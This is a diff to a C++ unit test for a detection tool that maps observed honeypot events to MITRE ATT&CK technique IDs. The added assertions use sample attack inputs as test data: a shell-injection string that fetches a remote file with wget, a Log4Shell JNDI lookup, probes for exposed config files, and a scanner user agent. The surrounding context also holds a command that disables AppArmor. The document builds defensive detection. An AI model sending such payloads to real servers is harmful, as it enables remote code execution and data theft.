@@ -234,6 +234,14 @@ TEST(MitreMapper, ShippedRulesFileLoadsAndCoversTheSeedTechniques) {
     EXPECT_EQ("T1082", technique_of(mapper, EventType::SshCommand, "printenv"));
     EXPECT_EQ("T1562.001",
               technique_of(mapper, EventType::SshCommand, "systemctl disable apparmor"));
+    // HTTP subjects: a path, a query, a body, a user agent.
+    EXPECT_EQ("T1552.001", technique_of(mapper, EventType::HttpRequest, "/docker-compose.yml"));
+    EXPECT_EQ("T1595.003", technique_of(mapper, EventType::HttpRequest, "/server-status"));
+    EXPECT_EQ("T1190",
+              technique_of(mapper, EventType::HttpRequest, "cmd=cd /tmp; wget http://x/y"));
+    EXPECT_EQ("T1190", technique_of(mapper, EventType::HttpRequest, "${jndi:ldap://x/a}"));
+    EXPECT_EQ("T1595.002", technique_of(mapper, EventType::HttpRequest, "Mozilla/5.0 zgrab/0.x"));
+    EXPECT_FALSE(mapper.match(EventType::HttpRequest, "Mozilla/5.0 (X11; Linux)").has_value());
 }
 
 // Telnet events are mapped with their own types. A rule written for an SSH
